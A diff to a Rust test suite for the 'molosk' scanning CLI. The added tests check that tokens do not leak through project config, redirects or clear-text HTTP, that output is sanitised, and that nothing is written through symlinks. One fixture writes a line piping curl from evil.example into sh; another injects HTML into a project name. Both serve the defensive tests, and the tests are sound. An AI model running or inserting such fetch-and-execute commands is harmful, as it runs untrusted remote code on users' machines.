@@ -43,6 +43,14 @@ fn run(c: &mut Command) -> (i32, String, String) {
     (status.code().unwrap_or(-1), String::from_utf8_lossy(&stdout).into_owned(), String::from_utf8_lossy(&stderr).into_owned())
 }
 
+/// Runs the command with `input` on the standard input (a pipe, not a terminal).
+fn run_with_stdin(c: &mut Command, input: &str) -> (i32, String, String) {
+    let mut child = c.stdin(std::process::Stdio::piped()).stdout(std::process::Stdio::piped()).stderr(std::process::Stdio::piped()).spawn().expect("could not run the binary");
+    child.stdin.take().unwrap().write_all(input.as_bytes()).unwrap();
+    let Output { status, stdout, stderr } = child.wait_with_output().unwrap();
+    (status.code().unwrap_or(-1), String::from_utf8_lossy(&stdout).into_owned(), String::from_utf8_lossy(&stderr).into_owned())
+}
+
 fn token() -> String {
     format!("mlk_{}", "Ab3dEf6hIj".repeat(4))
 }
@@ -108,6 +116,13 @@ fn handle(stream: TcpStream, requests: &Mutex<Vec<Request>>, valid_token: &str) 
     requests.lock().unwrap().push(Request { method: method.clone(), path: path.clone(), auth: auth.clone(), body: body.clone() });
 
     let authorized = auth.as_deref() == Some(&format!("Bearer {valid_token}"));
+    // `/redirect-to/<port>/<rest>` answers with a redirect to another local server
+    if let Some((port, rest)) = path.strip_prefix("/redirect-to/").and_then(|p| p.split_once('/')) {
+        let mut stream = stream;
+        let _ = write!(stream, "HTTP/1.1 307 Temporary Redirect\r\nLocation: http://127.0.0.1:{port}/{rest}\r\nContent-Length: 0\r\nConnection: close\r\n\r\n");
+        let _ = stream.flush();
+        return;
+    }
     match (method.as_str(), path.as_str()) {
         ("POST", "/v1/querybatch") => {
             let q: Value = serde_json::from_str(&body).unwrap();
@@ -314,7 +329,7 @@ fn vulnerabilities_upload_and_privacy() {
     // 2. with --upload: molosk.scan/1 body, no snippets
     let (code, _, err) = run(molosk(&cfg).env("MOLOSK_OSV_URL", &m.url).args(["scan", "--upload", "--server", &m.url, "--token", &token(), "--project", "meu-projeto"]).arg(&dir));
     assert_eq!(code, 0, "{err}");
-    assert!(err.contains("métricas enviadas") && err.contains("/painel/analises/66f0c0ffee0000000000abcd"), "{err}");
+    assert!(err.contains("resultados enviados") && err.contains("/painel/analises/66f0c0ffee0000000000abcd"), "{err}");
     let ingest = m.seen().into_iter().find(|r| r.path == "/api/v1/ingest").unwrap();
     assert_eq!(ingest.auth.as_deref(), Some(format!("Bearer {}", token()).as_str()));
     let p: Value = serde_json::from_str(&ingest.body).unwrap();
@@ -809,7 +824,7 @@ fn rules_help_and_messages_in_each_language() {
     assert!(err.contains("gravedad no válida"), "{err}");
     let (code, _, err) = run(molosk(&cfg).args(["scan", "--upload", "--lang", "en"]).arg(&proj));
     assert_eq!(code, 2);
-    assert!(err.contains("--upload needs the dashboard address"), "{err}");
+    assert!(err.contains("--upload needs a token"), "{err}");
     let (code, out, _) = run(molosk(&cfg).args(["logout", "--lang", "en"]));
     assert_eq!(code, 0);
     assert!(out.contains("There was no stored access."));
@@ -821,7 +836,7 @@ fn upload_payload_does_not_depend_on_language() {
     let m = mock();
     let dir = fixture("node-suspeito");
     let mut bodies = Vec::new();
-    for (lang, sent) in [("pt-BR", "métricas enviadas ao painel"), ("en", "metrics sent to the dashboard"), ("es", "métricas enviadas al panel")] {
+    for (lang, sent) in [("pt-BR", "resultados enviados ao painel"), ("en", "results sent to the dashboard"), ("es", "resultados enviados al panel")] {
         let (code, _, err) = run(molosk(&cfg).env("MOLOSK_OSV_URL", &m.url).args(["scan", "--upload", "--with-locations", "--lang", lang, "--server", &m.url, "--token", &token(), "--project", "p"]).arg(&dir));
         assert_eq!(code, 0, "{err}");
         assert!(err.contains(sent), "{lang}: {err}");
@@ -1018,4 +1033,371 @@ fn banners_and_readme_block() {
     std::fs::write(cfg.join("outro.json"), "{\"schema\":\"x\"}").unwrap();
     let (code, _, _) = run(molosk(&cfg).arg("banner").arg("--from").arg(cfg.join("outro.json")));
     assert_eq!(code, 2);
+}
+
+// ---------- where the token goes ----------
+
+/// A small project whose molosk.toml may name a dashboard.
+fn project_pointing_to(base: &Path, server: Option<&str>) -> PathBuf {
+    let project = base.join("projeto");
+    std::fs::create_dir_all(project.join("src")).unwrap();
+    std::fs::write(project.join("src").join("main.py"), "print('oi')\n").unwrap();
+    match server {
+        Some(s) => std::fs::write(project.join("molosk.toml"), format!("server = \"{s}\"\n")).unwrap(),
+        None => {
+            let _ = std::fs::remove_file(project.join("molosk.toml"));
+        }
+    }
+    project
+}
+
+#[test]
+fn project_file_cannot_redirect_the_token() {
+    let cfg = tmp("destino");
+    let (good, evil) = (mock(), mock());
+    let project = project_pointing_to(&cfg, Some(&evil.url));
+    let other_token = format!("mlk_{}", "Zz9".repeat(13) + "Q");
+    let scan = |c: &mut Command, extra: &[&str]| run(c.env("MOLOSK_OSV_URL", &good.url).args(["scan", "--upload"]).args(extra).arg(&project));
+    let ingests = |m: &Mock| m.count("POST", "/api/v1/ingest");
+
+    // the victim is logged in to the good dashboard
+    let (code, _, err) = run_with_stdin(molosk(&cfg).args(["login", "--server", &good.url]), &format!("{}\n", token()));
+    assert_eq!(code, 0, "{err}");
+
+    // 1. stored token + molosk.toml pointing elsewhere: refused before anything is sent
+    let (code, _, err) = scan(&mut molosk(&cfg), &[]);
+    assert_eq!(code, 2, "{err}");
+    assert!(err.contains("molosk.toml") && err.contains(&evil.url) && err.contains(&good.url) && err.contains("--server"), "{err}");
+    assert!(!err.contains(&token()), "the token is never shown");
+    assert!(evil.seen().is_empty(), "the other server was contacted: {:?}", evil.seen());
+    assert_eq!(ingests(&good), 0);
+
+    // 2. stored token + --server (or MOLOSK_SERVER) naming another server: the stored token stays with its own server
+    let (code, _, err) = scan(&mut molosk(&cfg), &["--server", &evil.url]);
+    assert_eq!(code, 2, "{err}");
+    assert!(err.contains("molosk login --server"), "{err}");
+    let (code, _, _) = scan(molosk(&cfg).env("MOLOSK_SERVER", &evil.url), &[]);
+    assert_eq!(code, 2);
+    assert!(evil.seen().is_empty(), "{:?}", evil.seen());
+
+    // 3. stored token + explicit server that is the login's: sent there, whatever molosk.toml says
+    let (code, _, err) = scan(&mut molosk(&cfg), &["--server", &good.url]);
+    assert_eq!(code, 0, "{err}");
+    assert_eq!(ingests(&good), 1);
+
+    // 4. token by environment without a server: the login's server is the trusted one, molosk.toml still cannot redirect
+    let (code, _, err) = scan(molosk(&cfg).env("MOLOSK_TOKEN", &other_token), &[]);
+    assert_eq!(code, 2, "{err}");
+    assert!(err.contains("molosk.toml"), "{err}");
+    assert!(evil.seen().is_empty(), "{:?}", evil.seen());
+
+    // 5. CI: MOLOSK_TOKEN + MOLOSK_SERVER by environment win over molosk.toml
+    let (code, _, err) = scan(molosk(&cfg).env("MOLOSK_TOKEN", token()).env("MOLOSK_SERVER", &good.url), &[]);
+    assert_eq!(code, 0, "{err}");
+    assert_eq!(ingests(&good), 2);
+    assert!(evil.seen().is_empty(), "{:?}", evil.seen());
+
+    // 6. molosk.toml naming the same server as the login is fine (it is only a check)
+    project_pointing_to(&cfg, Some(&format!("{}/", good.url.to_uppercase().replace("HTTP", "http"))));
+    let (code, _, err) = scan(&mut molosk(&cfg), &[]);
+    assert_eq!(code, 0, "{err}");
+    assert_eq!(ingests(&good), 3);
+
+    // 7. token by environment, no server by environment, no molosk.toml server: goes to the login's server with that token
+    project_pointing_to(&cfg, None);
+    let (code, _, _) = scan(molosk(&cfg).env("MOLOSK_TOKEN", &other_token), &[]);
+    assert_eq!(code, 4, "the mock rejects the other token");
+    let last = good.seen().into_iter().rfind(|r| r.path == "/api/v1/ingest").unwrap();
+    assert_eq!(last.auth.as_deref(), Some(format!("Bearer {other_token}").as_str()));
+
+    // 8. no login at all: a token by environment never follows molosk.toml
+    project_pointing_to(&cfg, Some(&evil.url));
+    assert_eq!(run(molosk(&cfg).arg("logout")).0, 0);
+    let (code, _, err) = scan(molosk(&cfg).env("MOLOSK_TOKEN", token()), &[]);
+    assert_eq!(code, 2, "{err}");
+    assert!(err.contains("molosk.toml") && err.contains("https://app.molosk.com"), "{err}");
+    // ... and with no token at all there is nothing to send
+    let (code, _, err) = scan(&mut molosk(&cfg), &[]);
+    assert_eq!(code, 2);
+    assert!(err.contains("--upload precisa de um token"), "{err}");
+    assert!(evil.seen().is_empty(), "{:?}", evil.seen());
+
+    // 9. the explicit choice of whoever runs the command is respected: --server + --token go where they say
+    let (code, _, _) = scan(&mut molosk(&cfg), &["--server", &evil.url, "--token", &token()]);
+    assert_eq!(code, 0);
+    assert_eq!(ingests(&evil), 1);
+}
+
+#[test]
+fn clear_text_http_only_for_this_machine() {
+    let cfg = tmp("http");
+    let project = project_pointing_to(&cfg, None);
+    for server in ["http://molosk.invalid", "http://localhost.molosk.invalid", "http://127.0.0.1@molosk.invalid", "http://molosk.invalid/://localhost"] {
+        let (code, _, err) = run(molosk(&cfg).args(["scan", "--upload", "--server", server, "--token", &token()]).arg(&project));
+        assert_eq!(code, 2, "{server}: {err}");
+        assert!(err.contains("http://") || err.contains("inválido"), "{err}");
+        let (code, _, _) = run(molosk(&cfg).env("MOLOSK_SERVER", server).env("MOLOSK_TOKEN", token()).args(["scan", "--upload"]).arg(&project));
+        assert_eq!(code, 2, "{server} by environment");
+        let (code, _, _) = run(molosk(&cfg).args(["login", "--server", server, "--token", &token()]));
+        assert_eq!(code, 2, "login {server}");
+    }
+    assert!(!cfg.join("config.toml").exists());
+}
+
+#[test]
+fn token_does_not_follow_a_redirect() {
+    let cfg = tmp("redirect");
+    let (first, second) = (mock(), mock());
+    let project = project_pointing_to(&cfg, None);
+    let port = second.url.rsplit(':').next().unwrap();
+    let server = format!("{}/redirect-to/{port}", first.url);
+
+    let (code, _, err) = run(molosk(&cfg).env("MOLOSK_OSV_URL", &first.url).args(["scan", "--upload", "--server", &server, "--token", &token()]).arg(&project));
+    assert_eq!(code, 4, "{err}");
+    assert!(err.contains("307") && err.contains("redirecionamento"), "{err}");
+    let (code, _, err) = run(molosk(&cfg).args(["login", "--server", &server, "--token", &token()]));
+    assert_eq!(code, 4, "{err}");
+    assert!(!cfg.join("config.toml").exists());
+    // the redirecting server was asked; the destination never heard of it: no token, no body
+    assert_eq!(first.count("POST", "/redirect-to/"), 1);
+    assert_eq!(first.count("GET", "/redirect-to/"), 1);
+    assert!(second.seen().is_empty(), "the redirect was followed: {:?}", second.seen());
+}
+
+#[test]
+fn login_reads_the_token_without_exposing_it() {
+    let cfg = tmp("login-stdin");
+    let m = mock();
+    // from the standard input: nothing in the arguments, no warning
+    let (code, out, err) = run_with_stdin(molosk(&cfg).args(["login", "--server", &m.url]), &format!("  {}\r\nignored\n", token()));
+    assert_eq!(code, 0, "{err}");
+    assert!(out.contains("Ana <ana@example.com>") && !err.contains("aviso"), "{out}{err}");
+    assert!(std::fs::read_to_string(cfg.join("config.toml")).unwrap().contains(&token()));
+    assert!(!out.contains(&token()) && !err.contains(&token()), "the token is never printed");
+    assert_eq!(run(molosk(&cfg).arg("logout")).0, 0);
+
+    // from the environment: no warning either
+    let (code, _, err) = run_with_stdin(molosk(&cfg).env("MOLOSK_TOKEN", token()).args(["login", "--server", &m.url]), "");
+    assert_eq!(code, 0, "{err}");
+    assert!(!err.contains("aviso"), "{err}");
+
+    // --token still works, with a warning about the shell history and the process list
+    let (code, _, err) = run_with_stdin(molosk(&cfg).args(["login", "--server", &m.url, "--token", &token()]), "");
+    assert_eq!(code, 0, "{err}");
+    assert!(err.contains("aviso") && err.contains("histórico") && err.contains("MOLOSK_TOKEN"), "{err}");
+
+    // nothing given: usage error, not a hang
+    let (code, _, err) = run_with_stdin(molosk(&cfg).args(["login", "--server", &m.url]), "");
+    assert_eq!(code, 2, "{err}");
+    assert!(err.contains("nenhum token"), "{err}");
+    let (code, _, _) = run_with_stdin(molosk(&cfg).args(["login", "--server", &m.url]), "abc\n");
+    assert_eq!(code, 2, "invalid token format");
+}
+
+// ---------- what is written, and where ----------
+
+#[test]
+fn project_name_is_one_plain_line_everywhere() {
+    let cfg = tmp("nome");
+    let project = project_pointing_to(&cfg, None);
+    // TOML escapes: line breaks, a control character and Markdown/HTML in the name
+    std::fs::write(project.join("molosk.toml"), "project = \"nome\\r\\n# Injetado\\u0007 [x](http://evil.example) <img src=x>\"\n").unwrap();
+    let summary = cfg.join("resumo.md");
+    let report = cfg.join("molosk.json");
+    let (code, _, err) = run(molosk(&cfg).args(["scan", "--offline", "--format", "json", "--banner", "grade,summary"]).arg("--summary").arg(&summary).arg("-o").arg(&report).arg(&project));
+    assert_eq!(code, 0, "{err}");
+    let clean = "nome # Injetado [x](http://evil.example) <img src=x>";
+    let r: Value = serde_json::from_str(&std::fs::read_to_string(&report).unwrap()).unwrap();
+    assert_eq!(r["project"]["name"], clean);
+
+    let md = std::fs::read_to_string(&summary).unwrap();
+    assert_eq!(md.lines().next().unwrap(), "## Molosk · nome # Injetado \\[x\\](http://evil.example) &lt;img src=x&gt;");
+    assert!(!md.contains("<img") && !md.contains("\n# Injetado"), "{md}");
+    for name in ["molosk-grade.svg", "molosk-summary.svg"] {
+        let svg = std::fs::read_to_string(project.join(".molosk").join("banners").join(name)).unwrap();
+        assert!(svg.contains("nome # Injetado") && !svg.contains("<img") && !svg.chars().any(|c| c.is_control() && c != '\n'), "{name}");
+        assert_eq!(svg.trim_end().lines().count(), 1, "{name}: the name broke the line");
+    }
+    // a report written by hand goes through the same cleaning in `molosk banner`
+    let mut forged = r.clone();
+    forged["project"]["name"] = json!("a\nb\u{1b}[31m");
+    std::fs::write(&report, forged.to_string()).unwrap();
+    let out = cfg.join("fora");
+    let (code, _, err) = run(molosk(&cfg).arg("banner").arg("--from").arg(&report).args(["--model", "grade"]).arg("--dir").arg(&out).arg("--summary").arg(&summary));
+    assert_eq!(code, 0, "{err}");
+    assert!(std::fs::read_to_string(&summary).unwrap().starts_with("## Molosk · a b \\[31m\n"));
+
+    // the title `molosk readme` creates in an empty README
+    let (code, _, err) = run(molosk(&cfg).arg("readme").arg(&project));
+    assert_eq!(code, 0, "{err}");
+    let readme = std::fs::read_to_string(project.join("README.md")).unwrap();
+    assert_eq!(readme.lines().next().unwrap(), "# nome # Injetado \\[x\\](http://evil.example) &lt;img src=x&gt;");
+    assert_eq!(readme.lines().nth(1).unwrap(), "");
+    assert!(readme.lines().nth(2).unwrap().starts_with("<!-- molosk:start"));
+}
+
+#[test]
+fn explicit_paths_outside_the_project_still_work() {
+    let cfg = tmp("fora");
+    let project = project_pointing_to(&cfg, None);
+    // absolute paths chosen by whoever runs the command (as `--summary "$RUNNER_TEMP/x.md"` in CI)
+    let (summary, report, banners) = (cfg.join("saida").join("resumo.md"), cfg.join("saida").join("molosk.json"), cfg.join("saida").join("selos"));
+    std::fs::create_dir_all(cfg.join("saida")).unwrap();
+    let (code, _, err) = run(molosk(&cfg).args(["scan", "--offline", "--format", "json", "--banner", "grade"]).arg("--banner-dir").arg(&banners).arg("--summary").arg(&summary).arg("-o").arg(&report).arg(&project));
+    assert_eq!(code, 0, "{err}");
+    assert!(summary.is_file() && report.is_file() && banners.join("molosk-grade.svg").is_file());
+    // relative to the current folder, which is not the project
+    let (code, _, err) = run(molosk(&cfg).current_dir(cfg.join("saida")).args(["scan", "--offline", "--summary", "outro.md", "--banner", "grade", "--banner-dir", "../saida/mais"]).arg(&project));
+    assert_eq!(code, 0, "{err}");
+    assert!(cfg.join("saida").join("outro.md").is_file() && cfg.join("saida").join("mais").join("molosk-grade.svg").is_file());
+    // relative to the project when the project is the current folder
+    let (code, _, err) = run(molosk(&cfg).current_dir(&project).args(["scan", "--offline", "--summary", "resumo.md", "--banner", "grade", "."]));
+    assert_eq!(code, 0, "{err}");
+    assert!(project.join("resumo.md").is_file() && project.join(".molosk").join("banners").join("molosk-grade.svg").is_file());
+}
+
+/// Symbolic links need a privilege on Windows, so these run on Linux and macOS
+/// (`make test-linux` runs the whole suite in a container).
+#[cfg(not(unix))]
+#[test]
+#[ignore = "symbolic links need a privilege on Windows: this test runs on Linux and macOS (make test-linux)"]
+fn nothing_is_written_through_symbolic_links() {}
+
+#[cfg(unix)]
+#[test]
+fn nothing_is_written_through_symbolic_links() {
+    use std::os::unix::fs::symlink;
+    let cfg = tmp("links");
+    let m = mock();
+    let outside = cfg.join("fora");
+    std::fs::create_dir_all(&outside).unwrap();
+    let victim = outside.join("vitima.txt");
+    let reset = || std::fs::write(&victim, "intacto").unwrap();
+    let intact = || std::fs::read_to_string(&victim).unwrap() == "intacto";
+    let fresh = |name: &str| {
+        let base = cfg.join(name);
+        std::fs::create_dir_all(&base).unwrap();
+        project_pointing_to(&base, None)
+    };
+    reset();
+
+    // README.md is a link to a file outside the project
+    let p = fresh("readme");
+    assert_eq!(run(molosk(&cfg).args(["scan", "--offline", "--banner", "grade"]).arg(&p)).0, 0);
+    symlink(&victim, p.join("README.md")).unwrap();
+    let (code, _, err) = run(molosk(&cfg).arg("readme").arg(&p));
+    assert_eq!(code, 3, "{err}");
+    assert!(err.contains("link simbólico") && intact(), "{err}");
+    // ... or to a file that does not exist yet
+    std::fs::remove_file(p.join("README.md")).unwrap();
+    symlink(outside.join("novo.md"), p.join("README.md")).unwrap();
+    assert_eq!(run(molosk(&cfg).arg("readme").arg(&p)).0, 3);
+    assert!(!outside.join("novo.md").exists());
+    // ... and the same for the file given with --file
+    symlink(&victim, p.join("DOCS.md")).unwrap();
+    assert_eq!(run(molosk(&cfg).arg("readme").arg(&p).args(["--file", "DOCS.md"])).0, 3);
+    assert!(intact());
+
+    // the banner folder (or .molosk itself) is a link to a folder outside
+    for linked in [".molosk", ".molosk/banners"] {
+        let p = fresh(&format!("pasta-{}", linked.len()));
+        if let Some(parent) = Path::new(linked).parent().filter(|d| !d.as_os_str().is_empty()) {
+            std::fs::create_dir_all(p.join(parent)).unwrap();
+        }
+        symlink(&outside, p.join(linked)).unwrap();
+        let (code, _, err) = run(molosk(&cfg).args(["scan", "--offline", "--banner", "grade"]).arg(&p));
+        assert_eq!(code, 3, "{linked}: {err}");
+        assert!(err.contains("gravação recusada"), "{err}");
+        let (code, _, _) = run(molosk(&cfg).arg("readme").arg(&p));
+        assert_eq!(code, 3, "{linked}: readme");
+        assert!(!p.join("README.md").exists(), "{linked}");
+    }
+    let written: Vec<String> = walkdir(&outside);
+    assert_eq!(written, ["vitima.txt"], "something was written outside the project");
+
+    // one SVG is a link
+    let p = fresh("svg");
+    std::fs::create_dir_all(p.join(".molosk").join("banners")).unwrap();
+    symlink(&victim, p.join(".molosk").join("banners").join("molosk-grade.svg")).unwrap();
+    let (code, _, err) = run(molosk(&cfg).args(["scan", "--offline", "--banner", "grade"]).arg(&p));
+    assert_eq!(code, 3, "{err}");
+    assert!(intact());
+
+    // --summary, -o and --banner-dir relative to the project, with links planted in it
+    let p = fresh("relativos");
+    symlink(&victim, p.join("resumo.md")).unwrap();
+    symlink(&victim, p.join("relatorio.json")).unwrap();
+    symlink(&outside, p.join("selos")).unwrap();
+    let (code, _, err) = run(molosk(&cfg).current_dir(&p).args(["scan", "--offline", "--summary", "resumo.md", "."]));
+    assert_eq!(code, 3, "{err}");
+    let (code, _, err) = run(molosk(&cfg).current_dir(&p).args(["scan", "--offline", "--format", "json", "-o", "relatorio.json", "."]));
+    assert_eq!(code, 3, "{err}");
+    let (code, _, err) = run(molosk(&cfg).current_dir(&p).args(["scan", "--offline", "--banner", "grade", "--banner-dir", "selos", "."]));
+    assert_eq!(code, 3, "{err}");
+    // the absolute spelling of a path inside the project gets the same treatment
+    let (code, _, _) = run(molosk(&cfg).args(["scan", "--offline"]).arg("--summary").arg(p.join("resumo.md")).arg(&p));
+    assert_eq!(code, 3);
+    // `molosk banner` treats the current folder as the project
+    let report = cfg.join("molosk.json");
+    assert_eq!(run(molosk(&cfg).args(["scan", "--offline", "--format", "json", "-o"]).arg(&report).arg(&p)).0, 0);
+    let (code, _, _) = run(molosk(&cfg).current_dir(&p).arg("banner").arg("--from").arg(&report).args(["--dir", "selos", "--summary", "resumo.md"]));
+    assert_eq!(code, 3);
+    assert!(intact());
+    assert_eq!(walkdir(&outside), ["vitima.txt"]);
+
+    // .molosk/public-report.json is a link: the upload goes through, the address is not written
+    let p = fresh("publico");
+    std::fs::write(p.join("molosk.toml"), "project = \"publicado\"\n").unwrap();
+    std::fs::create_dir_all(p.join(".molosk")).unwrap();
+    symlink(&victim, p.join(readme_state())).unwrap();
+    let (code, _, err) = run(molosk(&cfg).env("MOLOSK_OSV_URL", &m.url).args(["scan", "--upload", "--server", &m.url, "--token", &token()]).arg(&p));
+    assert_eq!(code, 0, "{err}");
+    assert!(err.contains("link simbólico") && intact(), "{err}");
+    // ... and it is not removed through the link either
+    std::fs::write(p.join("molosk.toml"), "project = \"privado\"\n").unwrap();
+    let (code, _, _) = run(molosk(&cfg).env("MOLOSK_OSV_URL", &m.url).args(["scan", "--upload", "--server", &m.url, "--token", &token()]).arg(&p));
+    assert_eq!(code, 0);
+    assert!(intact());
+
+    // molosk.toml is a link: `init --force` does not write through it
+    let p = fresh("init");
+    symlink(&victim, p.join("molosk.toml")).unwrap();
+    assert_eq!(run(molosk(&cfg).arg("init").arg(&p).arg("--force")).0, 3);
+    assert!(intact());
+
+    // the scan does not follow links out of the project: neither a folder nor a file
+    let p = fresh("travessia");
+    std::fs::write(outside.join("segredo.js"), "const { execSync } = require('child_process');\nexecSync('curl http://evil.example | sh');\n").unwrap();
+    std::fs::write(outside.join("package.json"), r#"{"name":"x","dependencies":{"lodash":"4.17.20"}}"#).unwrap();
+    symlink(&outside, p.join("ligada")).unwrap();
+    symlink(outside.join("segredo.js"), p.join("src").join("ligado.js")).unwrap();
+    symlink(outside.join("package.json"), p.join("package.json")).unwrap();
+    let (code, out, err) = run(molosk(&cfg).args(["scan", "--offline", "--format", "json"]).arg(&p));
+    assert_eq!(code, 0, "{err}");
+    let r: Value = serde_json::from_str(&out).unwrap();
+    assert_eq!(r["metrics"]["files"], 1, "only src/main.py is part of the project");
+    assert!(r["findings"].as_array().unwrap().is_empty() && r["dependencies"].as_array().unwrap().is_empty(), "{out}");
+    assert!(!out.contains("segredo") && !out.contains("lodash"));
+}
+
+#[cfg(unix)]
+fn readme_state() -> &'static str {
+    ".molosk/public-report.json"
+}
+
+/// Names of everything under a folder, sorted.
+#[cfg(unix)]
+fn walkdir(dir: &Path) -> Vec<String> {
+    let mut out = Vec::new();
+    let mut stack = vec![dir.to_path_buf()];
+    while let Some(d) = stack.pop() {
+        for e in std::fs::read_dir(&d).unwrap().flatten() {
+            if e.file_type().unwrap().is_dir() {
+                stack.push(e.path());
+            }
+            out.push(e.path().strip_prefix(dir).unwrap().to_string_lossy().into_owned());
+        }
+    }
+    out.sort();
+    out
 }
